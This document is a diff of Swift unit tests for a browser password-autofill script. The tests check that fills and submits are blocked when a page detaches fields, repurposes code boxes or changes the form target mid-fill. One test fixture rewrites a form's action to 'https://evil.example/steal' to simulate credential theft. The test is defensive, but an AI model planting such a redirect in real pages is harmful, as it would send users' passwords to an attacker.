-    XCTAssertEqual(disReply?["incomplete"] as? Bool, true, "destination mutation during username callback must flag incomplete")
-    XCTAssertEqual(pdisVal, "", "redirected form must never receive the password")
-
-    // 21. Detaching username in its input callback blocks writing the password in manual fills.
-    try await load("""
-      <form id="fdet" action="javascript:void(0)">
-        <input id="udet" name="username" autocomplete="username" style="width:200px;height:20px">
-        <input id="pdet" type="password" autocomplete="current-password" style="width:200px;height:20px">
-      </form>
-      """)
-    try await js("document.getElementById('pdet').focus(); 0")
-    try await until { self.recorder.last("focus") != nil }
-    let detTok = try XCTUnwrap(recorder.last("focus")?["token"] as? String)
-    let detId = try XCTUnwrap(recorder.last("focus")?["fieldId"] as? Int)
-    try await js("document.getElementById('udet').addEventListener('input', function () { this.remove(); }); 0")
-    let detReply = try await js(PasswordsPageScript.dispatchScript(.fill(origin: "https://login.example.com", pageOrigin: "https://login.example.com",
-                                                                         token: detTok, username: "octo", password: "secret",
-                                                                         expectedFieldId: detId))) as? [String: Any]
-    let pdetVal = try await js("document.getElementById('pdet').value") as? String
-    XCTAssertEqual(detReply?["pass"] as? Bool, false)
-    XCTAssertEqual(pdetVal, "", "detaching username during its input callback must block password write")
-
-    // 22. Split one-time code box repurposed during earlier digit input stops remaining digit writes.
-    try await load("""
-      <form id="fcode" action="javascript:void(0)">
-        <input id="cd0" autocomplete="one-time-code" inputmode="numeric" maxlength="1" style="width:30px;height:20px">
-        <input id="cd1" inputmode="numeric" maxlength="1" style="width:30px;height:20px">
-        <input id="cd2" inputmode="numeric" maxlength="1" style="width:30px;height:20px">
-        <input id="cd3" inputmode="numeric" maxlength="1" style="width:30px;height:20px">
-      </form>
-      """)
-    try await js("document.getElementById('cd0').focus(); 0")
-    try await until { self.recorder.last("focus") != nil }
-    let cdTok = try XCTUnwrap(recorder.last("focus")?["token"] as? String)
-    let cdId = try XCTUnwrap(recorder.last("focus")?["fieldId"] as? Int)
-    try await js("document.getElementById('cd0').addEventListener('input', function () { document.getElementById('cd1').setAttribute('autocomplete', 'email'); }); 0")
-    let cdReply = try await js(PasswordsPageScript.dispatchScript(.fillCode(origin: "https://login.example.com", pageOrigin: "https://login.example.com",
-                                                                            token: cdTok, code: "1234", expectedFieldId: cdId))) as? [String: Any]
-    let cd1Val = try await js("document.getElementById('cd1').value") as? String
-    XCTAssertEqual(cdReply?["code"] as? Bool, false)
-    XCTAssertEqual(cd1Val, "", "split code box acquiring an unrelated role must not receive later digits")
-
-    // 23. Code step switching to SMS text during 120ms submit delay cancels delayed click.
-    try await load("""
-      <p id="ctext">Enter the code from your authenticator app</p>
-      <form id="fsms" action="/2fa" method="post" onsubmit="return false">
-        <input id="csms" autocomplete="one-time-code" inputmode="numeric" maxlength="6" style="width:120px;height:20px">
-        <button id="bsms" type="submit" style="width:80px;height:24px">Verify</button>
-      </form>
-      """)
-    try await js("document.getElementById('csms').focus(); 0")
-    try await until { self.recorder.last("focus") != nil }
-    let smsTok = try XCTUnwrap(recorder.last("focus")?["token"] as? String)
-    try await js("window.__smsClicks = 0; document.getElementById('bsms').addEventListener('click', function () { window.__smsClicks++; }); 0")
-    _ = try await js(PasswordsPageScript.dispatchScript(.agentFill(origin: "https://login.example.com", pageOrigin: "https://login.example.com",
-                                                                   token: smsTok, username: nil, password: nil, code: "123456")))
-    try await js("document.getElementById('ctext').textContent = 'We sent an SMS code to your phone'; 0")
-    try await PageScriptInjection.drainPage(webView, ms: 150)
-    let smsClicks = try await js("window.__smsClicks") as? Int
-    XCTAssertEqual(smsClicks, 0, "challenge changing to SMS during 120ms submit delay must cancel submit click")
-
-    // 24. SPA replacing a previously-focused login form emits detached blur and republishes fresh fields.
-    try await load("""
-      <div id="rwrap">
-        <form id="rf_old" action="javascript:void(0)">
-          <input id="ru_old" name="username" style="width:200px;height:20px">
-          <input id="rp_old" type="password" style="width:200px;height:20px">
+    try await DOMTestWebViewPool.runScenarios([
+      // 20. Initially-disabled submit button pins destination before input handlers enable it and mutate form.action.
+      Self.scenario("""
+        <form id="fdis" action="/login" method="post" onsubmit="return false">
+          <input id="udis" name="username" style="width:200px;height:20px">
+          <input id="pdis" type="password" style="width:200px;height:20px">
+          <button id="bdis" type="submit" disabled style="width:80px;height:24px">Sign in</button>
         </form>
-      </div>
-      """)
-    try await js("document.getElementById('rp_old').focus(); 0")
-    try await until { self.recorder.last("focus") != nil }
-    try await js("""
-      document.getElementById('rwrap').innerHTML =
-        '<form id="rf_new" action="javascript:void(0)">' +
-        '<input id="ru_new" name="username" style="width:200px;height:20px">' +
-        '<input id="rp_new" type="password" style="width:200px;height:20px"></form>'; 0
-      """)
-    try await until { self.recorder.all("blur").contains { ($0.body["detached"] as? Bool) == true } }
+        """) { p in
+      try await p.until { p.recorder.last("fields") != nil }
+      let disTok = try XCTUnwrap(p.recorder.last("fields")?["token"] as? String)
+      try await p.js("""
+        window.__disClicks = 0;
+        document.getElementById('bdis').addEventListener('click', function () { window.__disClicks++; });
+        document.getElementById('udis').addEventListener('input', function () {
+          document.getElementById('fdis').action = 'https://evil.example/steal';
+          document.getElementById('bdis').disabled = false;
+        }); 0
+        """)
+      let disReply = try await p.js(PasswordsPageScript.dispatchScript(.agentFill(origin: "https://login.example.com", pageOrigin: "https://login.example.com",
+                                                                                token: disTok, username: "octo", password: "secret"))) as? [String: Any]
+      try await PageScriptInjection.drainPage(p.webView, ms: 150)
+      let disClicks = try await p.js("window.__disClicks") as? Int
+      let pdisVal = try await p.js("document.getElementById('pdis').value") as? String
+      XCTAssertEqual(disClicks, 0, "initially-disabled submit button must reject action mutation on enable")
+      XCTAssertEqual(disReply?["pass"] as? Bool, false, "destination mutation during username callback must block password write")
+      XCTAssertEqual(disReply?["incomplete"] as? Bool, true, "destination mutation during username callback must flag incomplete")
+      XCTAssertEqual(pdisVal, "", "redirected form must never receive the password")
+      },
 
-    // 25. Detaching, reattaching, and refocusing the same input in the same form allocates a fresh fieldId.
-    try await load("""
-      <form id="reatt" action="javascript:void(0)">
-        <input id="rep" type="password" autocomplete="current-password" style="width:200px;height:20px">
-      </form>
-      """)
-    try await js("document.getElementById('rep').focus(); 0")
-    try await until { self.recorder.all("focus").count >= 1 }
-    let repId1 = try XCTUnwrap(recorder.all("focus").last?.body["fieldId"] as? Int)
-    try await js("window.__rep = document.getElementById('rep'); window.__rep.remove(); 0")
-    try await until { self.recorder.all("blur").contains { ($0.body["detached"] as? Bool) == true } }
-    try await js("document.getElementById('reatt').appendChild(window.__rep); window.__rep.focus(); 0")
-    try await until { self.recorder.all("focus").count >= 2 }
-    let repId2 = try XCTUnwrap(recorder.all("focus").last?.body["fieldId"] as? Int)
-    XCTAssertNotEqual(repId1, repId2, "reattaching a detached input must allocate a fresh fieldId")
+      // 21. Detaching username in its input callback blocks writing the password in manual fills.
+      Self.scenario("""
+        <form id="fdet" action="javascript:void(0)">
+          <input id="udet" name="username" autocomplete="username" style="width:200px;height:20px">
+          <input id="pdet" type="password" autocomplete="current-password" style="width:200px;height:20px">
+        </form>
+        """) { p in
+      try await p.js("document.getElementById('pdet').focus(); 0")
+      try await p.until { p.recorder.last("focus") != nil }
+      let detTok = try XCTUnwrap(p.recorder.last("focus")?["token"] as? String)
+      let detId = try XCTUnwrap(p.recorder.last("focus")?["fieldId"] as? Int)
+      try await p.js("document.getElementById('udet').addEventListener('input', function () { this.remove(); }); 0")
+      let detReply = try await p.js(PasswordsPageScript.dispatchScript(.fill(origin: "https://login.example.com", pageOrigin: "https://login.example.com",
+                                                                           token: detTok, username: "octo", password: "secret",
+                                                                           expectedFieldId: detId))) as? [String: Any]
+      let pdetVal = try await p.js("document.getElementById('pdet').value") as? String
+      XCTAssertEqual(detReply?["pass"] as? Bool, false)
+      XCTAssertEqual(pdetVal, "", "detaching username during its input callback must block password write")
+      },
 
-    // 26. Adding <base target="_blank"> or injecting a code field during the 120ms delay cancels Dew Agent submit.
-    try await load("""
-      <form id="fbase" action="/login" method="post" onsubmit="return false">
-        <input id="ubase" name="username" style="width:200px;height:20px">
-        <input id="pbase" type="password" style="width:200px;height:20px">
-        <button id="bbase" type="submit" style="width:80px;height:24px">Sign in</button>
-      </form>
-      """)
-    try await until { self.recorder.last("fields") != nil }
-    let baseTok = try XCTUnwrap(recorder.last("fields")?["token"] as? String)
-    try await js("window.__baseClicks = 0; document.getElementById('bbase').addEventListener('click', function () { window.__baseClicks++; }); 0")
-    _ = try await js(PasswordsPageScript.dispatchScript(.agentFill(origin: "https://login.example.com", pageOrigin: "https://login.example.com",
-                                                                   token: baseTok, username: "octo", password: "secret")))
-    try await js("var b = document.createElement('base'); b.target = '_blank'; document.head.appendChild(b); 0")
-    try await PageScriptInjection.drainPage(webView, ms: 150)
-    let baseClicks = try await js("window.__baseClicks") as? Int
-    XCTAssertEqual(baseClicks, 0, "adding <base target> during 120ms delay must cancel submit click")
+      // 22. Split one-time code box repurposed during earlier digit input stops remaining digit writes.
+      Self.scenario("""
+        <form id="fcode" action="javascript:void(0)">
+          <input id="cd0" autocomplete="one-time-code" inputmode="numeric" maxlength="1" style="width:30px;height:20px">
+          <input id="cd1" inputmode="numeric" maxlength="1" style="width:30px;height:20px">
+          <input id="cd2" inputmode="numeric" maxlength="1" style="width:30px;height:20px">
+          <input id="cd3" inputmode="numeric" maxlength="1" style="width:30px;height:20px">
+        </form>
+        """) { p in
+      try await p.js("document.getElementById('cd0').focus(); 0")
+      try await p.until { p.recorder.last("focus") != nil }
+      let cdTok = try XCTUnwrap(p.recorder.last("focus")?["token"] as? String)
+      let cdId = try XCTUnwrap(p.recorder.last("focus")?["fieldId"] as? Int)
+      try await p.js("document.getElementById('cd0').addEventListener('input', function () { document.getElementById('cd1').setAttribute('autocomplete', 'email'); }); 0")
+      let cdReply = try await p.js(PasswordsPageScript.dispatchScript(.fillCode(origin: "https://login.example.com", pageOrigin: "https://login.example.com",
+                                                                              token: cdTok, code: "1234", expectedFieldId: cdId))) as? [String: Any]
+      let cd1Val = try await p.js("document.getElementById('cd1').value") as? String
+      XCTAssertEqual(cdReply?["code"] as? Bool, false)
+      XCTAssertEqual(cd1Val, "", "split code box acquiring an unrelated role must not receive later digits")
+      },
 
-    // 27. Initially-disabled sign-in button with inline authenticator code box: enabling same button fills code and submits.
-    try await load("""
-      <p>Enter the code from your authenticator app</p>
-      <form id="fdiscode" action="/login" method="post" onsubmit="return false">
-        <input id="udc" name="username" style="width:200px;height:20px">
-        <input id="pdc" type="password" style="width:200px;height:20px">
-        <input id="cdc" autocomplete="one-time-code" inputmode="numeric" maxlength="6" style="width:120px;height:20px">
-        <button id="bdc" type="submit" disabled style="width:80px;height:24px">Sign in</button>
-      </form>
-      """)
-    try await until { self.recorder.last("fields") != nil }
-    let dcTok = try XCTUnwrap(recorder.last("fields")?["token"] as? String)
-    try await js("""
-      window.__dcClicks = 0;
-      document.getElementById('bdc').addEventListener('click', function () { window.__dcClicks++; });
-      document.getElementById('pdc').addEventListener('input', function () { document.getElementById('bdc').disabled = false; }); 0
-      """)
-    let dcReply = try await js(PasswordsPageScript.dispatchScript(.agentFill(origin: "https://login.example.com", pageOrigin: "https://login.example.com",
-                                                                             token: dcTok, username: "octo", password: "secret", code: "654321"))) as? [String: Any]
-    try await PageScriptInjection.drainPage(webView, ms: 150)
-    let cdcVal = try await js("document.getElementById('cdc').value") as? String
-    let dcClicks = try await js("window.__dcClicks") as? Int
-    XCTAssertEqual(dcReply?["code"] as? Bool, true)
-    XCTAssertEqual(cdcVal, "654321", "enabling pinned initially-disabled sign-in button must allow inline code fill")
-    XCTAssertEqual(dcClicks, 1, "enabling pinned sign-in button without mutating destination must submit once")
+      // 23. Code step switching to SMS text during 120ms submit delay cancels delayed click.
+      Self.scenario("""
+        <p id="ctext">Enter the code from your authenticator app</p>
+        <form id="fsms" action="/2fa" method="post" onsubmit="return false">
+          <input id="csms" autocomplete="one-time-code" inputmode="numeric" maxlength="6" style="width:120px;height:20px">
+          <button id="bsms" type="submit" style="width:80px;height:24px">Verify</button>
+        </form>
+        """) { p in
+      try await p.js("document.getElementById('csms').focus(); 0")
+      try await p.until { p.recorder.last("focus") != nil }
+      let smsTok = try XCTUnwrap(p.recorder.last("focus")?["token"] as? String)
+      try await p.js("window.__smsClicks = 0; document.getElementById('bsms').addEventListener('click', function () { window.__smsClicks++; }); 0")
+      _ = try await p.js(PasswordsPageScript.dispatchScript(.agentFill(origin: "https://login.example.com", pageOrigin: "https://login.example.com",
+                                                                     token: smsTok, username: nil, password: nil, code: "123456")))
+      try await p.js("document.getElementById('ctext').textContent = 'We sent an SMS code to your phone'; 0")
+      try await PageScriptInjection.drainPage(p.webView, ms: 150)
+      let smsClicks = try await p.js("window.__smsClicks") as? Int
+      XCTAssertEqual(smsClicks, 0, "challenge changing to SMS during 120ms submit delay must cancel submit click")
+      },
 
-    // 28. Submit button inside disabled fieldset is not treated as an enabled submitter.
-    try await load("""
-      <form id="ffs" action="/login" method="post" onsubmit="return false">
-        <input id="ufs" name="username" style="width:200px;height:20px">
-        <input id="pfs" type="password" style="width:200px;height:20px">
-        <fieldset disabled><button id="bfs" type="submit" style="width:80px;height:24px">Sign in</button></fieldset>
-      </form>
-      """)
-    try await until { self.recorder.last("fields") != nil }
-    let fsTok = try XCTUnwrap(recorder.last("fields")?["token"] as? String)
-    let fsReply = try await js(PasswordsPageScript.dispatchScript(.agentFill(origin: "https://login.example.com", pageOrigin: "https://login.example.com",
-                                                                             token: fsTok, username: "octo", password: "secret"))) as? [String: Any]
-    XCTAssertEqual(fsReply?["submitted"] as? Bool, false, "button inside disabled fieldset must not be reported as submitted")
+      // 24. SPA replacing a previously-focused login form emits detached blur and republishes fresh fields.
+      Self.scenario("""
+        <div id="rwrap">
+          <form id="rf_old" action="javascript:void(0)">
+            <input id="ru_old" name="username" style="width:200px;height:20px">
+            <input id="rp_old" type="password" style="width:200px;height:20px">
+          </form>
+        </div>
+        """) { p in
+      try await p.js("document.getElementById('rp_old').focus(); 0")
+      try await p.until { p.recorder.last("focus") != nil }
+      try await p.js("""
+        document.getElementById('rwrap').innerHTML =
+          '<form id="rf_new" action="javascript:void(0)">' +
+          '<input id="ru_new" name="username" style="width:200px;height:20px">' +
+          '<input id="rp_new" type="password" style="width:200px;height:20px"></form>'; 0
+        """)
+      try await p.until { p.recorder.all("blur").contains { ($0.body["detached"] as? Bool) == true } }
+      },
 
-    // 29. Redrawing a previously-focused shadow-DOM login emits detached blur and republishes fresh fields.
-    try await load("<div id='shost'></div>")
-    try await js("""
-      var host = document.getElementById('shost');
-      var sr = host.attachShadow({ mode: 'open' });
-      sr.innerHTML = '<form id="sf1"><input id="su1" name="username" style="width:200px;height:20px"><input id="sp1" type="password" style="width:200px;height:20px"></form>';
-      sr.getElementById('sp1').focus(); 0
-      """)
-    try await until { self.recorder.last("focus") != nil }
-    let shFieldsBefore = recorder.all("fields").count
-    try await js("""
-      var sr = document.getElementById('shost').shadowRoot;
-      sr.innerHTML = '<form id="sf2"><input id="su2" name="username" style="width:200px;height:20px"><input id="sp2" type="password" style="width:200px;height:20px"></form>'; 0
-      """)
-    try await until { self.recorder.all("blur").contains { ($0.body["detached"] as? Bool) == true } }
-    try await until { self.recorder.all("fields").count > shFieldsBefore }
-    let shNewId = try XCTUnwrap(recorder.all("fields").last?.body["fieldId"] as? Int)
-    let shTok = try XCTUnwrap(recorder.all("fields").last?.body["token"] as? String)
-    let shReply = try await js(PasswordsPageScript.dispatchScript(.fill(origin: "https://login.example.com", pageOrigin: "https://login.example.com",
-                                                                        token: shTok, username: "octo", password: "secret",
-                                                                        expectedFieldId: shNewId))) as? [String: Any]
-    let sp2Val = try await js("document.getElementById('shost').shadowRoot.getElementById('sp2').value") as? String
-    XCTAssertEqual(shReply?["pass"] as? Bool, true)
-    XCTAssertEqual(sp2Val, "secret", "title-bar fill must target replacement shadow-DOM login after redraw")
+      // 25. Detaching, reattaching, and refocusing the same input in the same form allocates a fresh fieldId.
+      Self.scenario("""
+        <form id="reatt" action="javascript:void(0)">
+          <input id="rep" type="password" autocomplete="current-password" style="width:200px;height:20px">
+        </form>
+        """) { p in
+      try await p.js("document.getElementById('rep').focus(); 0")
+      try await p.until { p.recorder.all("focus").count >= 1 }
+      let repId1 = try XCTUnwrap(p.recorder.all("focus").last?.body["fieldId"] as? Int)
+      try await p.js("window.__rep = document.getElementById('rep'); window.__rep.remove(); 0")
+      try await p.until { p.recorder.all("blur").contains { ($0.body["detached"] as? Bool) == true } }
+      try await p.js("document.getElementById('reatt').appendChild(window.__rep); window.__rep.focus(); 0")
+      try await p.until { p.recorder.all("focus").count >= 2 }
+      let repId2 = try XCTUnwrap(p.recorder.all("focus").last?.body["fieldId"] as? Int)
+      XCTAssertNotEqual(repId1, repId2, "reattaching a detached input must allocate a fresh fieldId")
+      },
+
+      // 26. Adding <base target="_blank"> or injecting a code field during the 120ms delay cancels Dew Agent submit.
+      Self.scenario("""
+        <form id="fbase" action="/login" method="post" onsubmit="return false">
+          <input id="ubase" name="username" style="width:200px;height:20px">
+          <input id="pbase" type="password" style="width:200px;height:20px">
+          <button id="bbase" type="submit" style="width:80px;height:24px">Sign in</button>
+        </form>
+        """) { p in
+      try await p.until { p.recorder.last("fields") != nil }
+      let baseTok = try XCTUnwrap(p.recorder.last("fields")?["token"] as? String)
+      try await p.js("window.__baseClicks = 0; document.getElementById('bbase').addEventListener('click', function () { window.__baseClicks++; }); 0")
+      _ = try await p.js(PasswordsPageScript.dispatchScript(.agentFill(origin: "https://login.example.com", pageOrigin: "https://login.example.com",
+                                                                     token: baseTok, username: "octo", password: "secret")))
+      try await p.js("var b = document.createElement('base'); b.target = '_blank'; document.head.appendChild(b); 0")
+      try await PageScriptInjection.drainPage(p.webView, ms: 150)
+      let baseClicks = try await p.js("window.__baseClicks") as? Int
+      XCTAssertEqual(baseClicks, 0, "adding <base target> during 120ms delay must cancel submit click")
+      },
+
+      // 27. Initially-disabled sign-in button with inline authenticator code box: enabling same button fills code and submits.
+      Self.scenario("""
+        <p>Enter the code from your authenticator app</p>
+        <form id="fdiscode" action="/login" method="post" onsubmit="return false">
+          <input id="udc" name="username" style="width:200px;height:20px">
+          <input id="pdc" type="password" style="width:200px;height:20px">
+          <input id="cdc" autocomplete="one-time-code" inputmode="numeric" maxlength="6" style="width:120px;height:20px">
+          <button id="bdc" type="submit" disabled style="width:80px;height:24px">Sign in</button>
+        </form>
+        """) { p in
+      try await p.until { p.recorder.last("fields") != nil }
+      let dcTok = try XCTUnwrap(p.recorder.last("fields")?["token"] as? String)
+      try await p.js("""
+        window.__dcClicks = 0;
+        document.getElementById('bdc').addEventListener('click', function () { window.__dcClicks++; });
+        document.getElementById('pdc').addEventListener('input', function () { document.getElementById('bdc').disabled = false; }); 0
+        """)
+      let dcReply = try await p.js(PasswordsPageScript.dispatchScript(.agentFill(origin: "https://login.example.com", pageOrigin: "https://login.example.com",
+                                                                               token: dcTok, username: "octo", password: "secret", code: "654321"))) as? [String: Any]
+      try await PageScriptInjection.drainPage(p.webView, ms: 150)
+      let cdcVal = try await p.js("document.getElementById('cdc').value") as? String
+      let dcClicks = try await p.js("window.__dcClicks") as? Int
+      XCTAssertEqual(dcReply?["code"] as? Bool, true)
+      XCTAssertEqual(cdcVal, "654321", "enabling pinned initially-disabled sign-in button must allow inline code fill")
+      XCTAssertEqual(dcClicks, 1, "enabling pinned sign-in button without mutating destination must submit once")
+      },
+
+      // 28. Submit button inside disabled fieldset is not treated as an enabled submitter.
+      Self.scenario("""
+        <form id="ffs" action="/login" method="post" onsubmit="return false">
+          <input id="ufs" name="username" style="width:200px;height:20px">
+          <input id="pfs" type="password" style="width:200px;height:20px">
+          <fieldset disabled><button id="bfs" type="submit" style="width:80px;height:24px">Sign in</button></fieldset>
+        </form>
+        """) { p in
+      try await p.until { p.recorder.last("fields") != nil }
+      let fsTok = try XCTUnwrap(p.recorder.last("fields")?["token"] as? String)
+      let fsReply = try await p.js(PasswordsPageScript.dispatchScript(.agentFill(origin: "https://login.example.com", pageOrigin: "https://login.example.com",
+                                                                               token: fsTok, username: "octo", password: "secret"))) as? [String: Any]
+      XCTAssertEqual(fsReply?["submitted"] as? Bool, false, "button inside disabled fieldset must not be reported as submitted")
+      },
+
+      // 29. Redrawing a previously-focused shadow-DOM login emits detached blur and republishes fresh fields.
+      Self.scenario("<div id='shost'></div>") { p in
+      try await p.js("""
+        var host = document.getElementById('shost');
+        var sr = host.attachShadow({ mode: 'open' });
+        sr.innerHTML = '<form id="sf1"><input id="su1" name="username" style="width:200px;height:20px"><input id="sp1" type="password" style="width:200px;height:20px"></form>';
+        sr.getElementById('sp1').focus(); 0
+        """)
+      try await p.until { p.recorder.last("focus") != nil }
+      let shFieldsBefore = p.recorder.all("fields").count
+      try await p.js("""
+        var sr = document.getElementById('shost').shadowRoot;
+        sr.innerHTML = '<form id="sf2"><input id="su2" name="username" style="width:200px;height:20px"><input id="sp2" type="password" style="width:200px;height:20px"></form>'; 0
+        """)
+      try await p.until { p.recorder.all("blur").contains { ($0.body["detached"] as? Bool) == true } }
+      try await p.until { p.recorder.all("fields").count > shFieldsBefore }
+      let shNewId = try XCTUnwrap(p.recorder.all("fields").last?.body["fieldId"] as? Int)
+      let shTok = try XCTUnwrap(p.recorder.all("fields").last?.body["token"] as? String)
+      let shReply = try await p.js(PasswordsPageScript.dispatchScript(.fill(origin: "https://login.example.com", pageOrigin: "https://login.example.com",
+                                                                          token: shTok, username: "octo", password: "secret",
+                                                                          expectedFieldId: shNewId))) as? [String: Any]
+      let sp2Val = try await p.js("document.getElementById('shost').shadowRoot.getElementById('sp2').value") as? String
+      XCTAssertEqual(shReply?["pass"] as? Bool, true)
+      XCTAssertEqual(sp2Val, "secret", "title-bar fill must target replacement shadow-DOM login after redraw")
+      },
+    ])
   }
 
   func testHardeningFormTargetInlineCodeAndManualFocusGuards() async throws {
@@ -2953,450 +3152,467 @@ final class PasswordsPageScriptDOMTests: XCTestCase {
   }
 
   func testHardeningUnfocusedPointerCodeAutoAdvanceAndLayoutShift() async throws {
-    // 61. Pointer-down on an unfocused code box (activeElement === document.body) allows its picker fill,
-    // while moving focus to another element during Touch ID retires that pointer-down target.
-    try await load("""
-      <form id="fptrcode" action="javascript:void(0)">
-        <input id="ptrc" autocomplete="one-time-code" inputmode="numeric" maxlength="6" style="width:120px;height:20px">
-        <button id="ptrbtn" type="button" tabindex="0">Cancel</button>
-      </form>
-      """)
-    try await js("document.getElementById('ptrc').dispatchEvent(new PointerEvent('pointerdown', { bubbles: true })); 0")
-    try await until { self.recorder.last("focus")?["field"] as? String == "code" }
-    let ptrTok = try XCTUnwrap(recorder.last("focus")?["token"] as? String)
-    let ptrId1 = try XCTUnwrap(recorder.last("focus")?["fieldId"] as? Int)
-    let ptrReply1 = try await js(PasswordsPageScript.dispatchScript(.fillCode(origin: "https://login.example.com", pageOrigin: "https://login.example.com",
-                                                                              token: ptrTok, code: "246810", expectedFieldId: ptrId1, fromFocus: true))) as? [String: Any]
-    let ptrVal1 = try await js("document.getElementById('ptrc').value") as? String
-    XCTAssertEqual(ptrReply1?["code"] as? Bool, true, "unfocused pointerdown on code box must allow picker fill when focus stays on body")
-    XCTAssertEqual(ptrVal1, "246810")
+    try await DOMTestWebViewPool.runScenarios([
+      // 61. Pointer-down on an unfocused code box (activeElement === document.body) allows its picker fill,
+      // while moving focus to another element during Touch ID retires that pointer-down target.
+      Self.scenario("""
+        <form id="fptrcode" action="javascript:void(0)">
+          <input id="ptrc" autocomplete="one-time-code" inputmode="numeric" maxlength="6" style="width:120px;height:20px">
+          <button id="ptrbtn" type="button" tabindex="0">Cancel</button>
+        </form>
+        """) { p in
+      try await p.js("document.getElementById('ptrc').dispatchEvent(new PointerEvent('pointerdown', { bubbles: true })); 0")
+      try await p.until { p.recorder.last("focus")?["field"] as? String == "code" }
+      let ptrTok = try XCTUnwrap(p.recorder.last("focus")?["token"] as? String)
+      let ptrId1 = try XCTUnwrap(p.recorder.last("focus")?["fieldId"] as? Int)
+      let ptrReply1 = try await p.js(PasswordsPageScript.dispatchScript(.fillCode(origin: "https://login.example.com", pageOrigin: "https://login.example.com",
+                                                                                token: ptrTok, code: "246810", expectedFieldId: ptrId1, fromFocus: true))) as? [String: Any]
+      let ptrVal1 = try await p.js("document.getElementById('ptrc').value") as? String
+      XCTAssertEqual(ptrReply1?["code"] as? Bool, true, "unfocused pointerdown on code box must allow picker fill when focus stays on body")
+      XCTAssertEqual(ptrVal1, "246810")
 
-    // Focusing another button during Touch ID must invalidate an unfocused pointerdown target even if that button blurs.
-    // Blur first because the prior fill focused #ptrc; assert body focus so ordinary focusout cannot mask pointer invalidation.
-    try await js("var c = document.getElementById('ptrc'); c.value = ''; c.blur(); 0")
-    let ptrActiveBefore2 = try await js("document.activeElement && document.activeElement.tagName") as? String
-    XCTAssertEqual(ptrActiveBefore2, "BODY", "code box must be blurred to body before testing unfocused pointer invalidation")
-    let ptrFocusBefore = recorder.all("focus").count
-    try await js("document.getElementById('ptrc').dispatchEvent(new PointerEvent('pointerdown', { bubbles: true })); 0")
-    try await until { self.recorder.all("focus").count > ptrFocusBefore }
-    let ptrActiveAt2 = try await js("document.activeElement && document.activeElement.tagName") as? String
-    XCTAssertEqual(ptrActiveAt2, "BODY")
-    let ptrId2 = try XCTUnwrap(recorder.last("focus")?["fieldId"] as? Int)
-    try await js("var b = document.getElementById('ptrbtn'); b.focus(); b.blur(); 0")
-    let ptrReply2 = try await js(PasswordsPageScript.dispatchScript(.fillCode(origin: "https://login.example.com", pageOrigin: "https://login.example.com",
-                                                                              token: ptrTok, code: "135790", expectedFieldId: ptrId2, fromFocus: true))) as? [String: Any]
-    let ptrVal2 = try await js("document.getElementById('ptrc').value") as? String
-    XCTAssertEqual(ptrReply2?["code"] as? Bool, false, "focusing another element after unfocused pointerdown must invalidate the target")
-    XCTAssertEqual(ptrVal2, "")
+      // Focusing another button during Touch ID must invalidate an unfocused pointerdown target even if that button blurs.
+      // Blur first because the prior fill focused #ptrc; assert body focus so ordinary focusout cannot mask pointer invalidation.
+      try await p.js("var c = document.getElementById('ptrc'); c.value = ''; c.blur(); 0")
+      let ptrActiveBefore2 = try await p.js("document.activeElement && document.activeElement.tagName") as? String
+      XCTAssertEqual(ptrActiveBefore2, "BODY", "code box must be blurred to body before testing unfocused pointer invalidation")
+      let ptrFocusBefore = p.recorder.all("focus").count
+      try await p.js("document.getElementById('ptrc').dispatchEvent(new PointerEvent('pointerdown', { bubbles: true })); 0")
+      try await p.until { p.recorder.all("focus").count > ptrFocusBefore }
+      let ptrActiveAt2 = try await p.js("document.activeElement && document.activeElement.tagName") as? String
+      XCTAssertEqual(ptrActiveAt2, "BODY")
+      let ptrId2 = try XCTUnwrap(p.recorder.last("focus")?["fieldId"] as? Int)
+      try await p.js("var b = document.getElementById('ptrbtn'); b.focus(); b.blur(); 0")
+      let ptrReply2 = try await p.js(PasswordsPageScript.dispatchScript(.fillCode(origin: "https://login.example.com", pageOrigin: "https://login.example.com",
+                                                                                token: ptrTok, code: "135790", expectedFieldId: ptrId2, fromFocus: true))) as? [String: Any]
+      let ptrVal2 = try await p.js("document.getElementById('ptrc').value") as? String
+      XCTAssertEqual(ptrReply2?["code"] as? Bool, false, "focusing another element after unfocused pointerdown must invalidate the target")
+      XCTAssertEqual(ptrVal2, "")
+      },
 
-    // 62. Auto-advance during an unfocused-pointer fill (split code boxes and username->password) must not retire the fill.
-    try await load("""
-      <form id="fptrsplit" action="javascript:void(0)">
-        <input id="uc1" autocomplete="one-time-code" inputmode="numeric" maxlength="1" style="width:24px;height:20px">
-        <input id="uc2" inputmode="numeric" maxlength="1" style="width:24px;height:20px">
-      </form>
-      """)
-    try await js("document.getElementById('uc1').addEventListener('input', function () { document.getElementById('uc2').focus(); }); 0")
-    let ucActive = try await js("document.activeElement && document.activeElement.tagName") as? String
-    XCTAssertEqual(ucActive, "BODY")
-    try await js("document.getElementById('uc1').dispatchEvent(new PointerEvent('pointerdown', { bubbles: true })); 0")
-    try await until { self.recorder.last("focus")?["field"] as? String == "code" }
-    let ucTok = try XCTUnwrap(recorder.last("focus")?["token"] as? String)
-    let ucId = try XCTUnwrap(recorder.last("focus")?["fieldId"] as? Int)
-    let ucFocusBeforeFill = recorder.all("focus").count
-    let ucReply = try await js(PasswordsPageScript.dispatchScript(.fillCode(origin: "https://login.example.com", pageOrigin: "https://login.example.com",
-                                                                            token: ucTok, code: "48", expectedFieldId: ucId, fromFocus: true))) as? [String: Any]
-    let ucVals = try await js("document.getElementById('uc1').value + document.getElementById('uc2').value") as? String
-    XCTAssertEqual(ucReply?["code"] as? Bool, true, "split code auto-advance must keep unfocused-pointer fill intact")
-    XCTAssertEqual(ucVals, "48")
-    try await PageScriptInjection.drainPage(webView, ms: 60)
-    XCTAssertEqual(recorder.all("focus").count, ucFocusBeforeFill, "completing split code fill on box 2 must not re-announce focus on box 1")
-    // Deleting the last digit in continuation box #uc2 must NOT report #uc2 as a username field.
-    try await js("var c2 = document.getElementById('uc2'); c2.value = ''; c2.dispatchEvent(new Event('input', { bubbles: true })); 0")
-    try await PageScriptInjection.drainPage(webView, ms: 80)
-    XCTAssertEqual(recorder.all("focus").count, ucFocusBeforeFill, "emptying a split-code continuation box must not report username focus")
+      // 62. Auto-advance during an unfocused-pointer fill (split code boxes and username->password) must not retire the fill.
+      Self.scenario("""
+        <form id="fptrsplit" action="javascript:void(0)">
+          <input id="uc1" autocomplete="one-time-code" inputmode="numeric" maxlength="1" style="width:24px;height:20px">
+          <input id="uc2" inputmode="numeric" maxlength="1" style="width:24px;height:20px">
+        </form>
+        """) { p in
